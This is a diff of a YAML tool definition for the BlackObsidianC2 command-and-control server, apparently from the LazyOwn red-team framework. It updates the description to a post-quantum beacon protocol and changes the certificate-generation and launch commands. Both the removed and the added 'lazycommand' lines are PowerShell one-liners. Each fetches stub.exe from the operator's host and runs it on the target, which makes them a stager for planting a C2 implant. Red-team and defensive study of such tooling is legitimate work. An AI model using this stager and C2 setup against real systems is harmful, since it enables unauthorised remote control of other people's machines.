@@ -1,10 +1,12 @@
 name: BlackObsidianC2
-description: 'Black Obsidian is a next-generation C2 (Command & Control) server designed for professional Red Team operations. Built with Go and PocketBase, it offers a modern and specialized alternative to complex C2 servers while maintaining agility, security, and customization ease.
-  USAGE: 
+description: 'Black Obsidian C2 built with Go and PocketBase, speaking the unified
+  post-quantum lazybeacon/2 protocol (ephemeral X25519 + ML-KEM-768 hybrid KEM,
+  HKDF-SHA256 directional keys, AES-256-GCM framed envelopes, replay window).
+  USAGE:
   ./c2-server serve --https=0.0.0.0:4444
   '
 author: LazyOwn RedTeam
-version: '1.0'
+version: '2.0'
 enabled: true
 update: true
 params:
@@ -22,10 +24,10 @@ tool:
   name: BlackObsidianC2
   repo_url: https://github.com/grisuno/BlackObsidianC2.git
   install_path: external/.exploit/BlackObsidianC2
-  install_command: go get github.com/pocketbase/pocketbase ; go build -o c2-server
-  execute_command: openssl genpkey -algorithm RSA -out key.pem -pkeyopt rsa_keygen_bits:2048 ; openssl req -new -x509 -key key.pem -out cert.pem -days 365 -subj "/C=CL/ST=Hack/L=World/O=C2/CN=127.0.0.1" ; openssl pkcs8 -topk8 -nocrypt -in key.pem -out key_go.pem ;  export TLS_CERT=./cert.pem ; export TLS_KEY=./key_go.pem ; export C2_AES_KEY={aes_key} ;  ./c2-server serve --https=0.0.0.0:{lport}
-  lazycommand: encodewinbase64 powershell -c 'Invoke-WebRequest "http://{lhost}/stub.exe"
-    -OutFile "stub.exe"; Start-Process "stub.exe"'
+  install_command: go build -o c2-server
+  execute_command: openssl ecparam -name prime256v1 -genkey -noout -out key.pem ; openssl req -new -x509 -key key.pem -out cert.pem -days 365 -subj "/C=CL/ST=Hack/L=World/O=C2/CN={lhost}" ; export TLS_CERT=./cert.pem ; export TLS_KEY=./key.pem ; ./c2-server serve --https=0.0.0.0:{lport}
+  lazycommand: powershell -nop -c "curl.exe -s -o %TEMP%/stub.exe https://{lhost}:{lport}/s/stub.exe; Start-Process (Join-Path $env:TEMP 'stub.exe')"
   env:
-    LAZYOWN_AES_KEY: "{aes_key}"
+    LAZYOWN_PROTOCOL_ID: "lazybeacon/2"
+    LAZYOWN_BEACON_KEM: "X25519+ML-KEM-768"
 category: 10. Command & Control
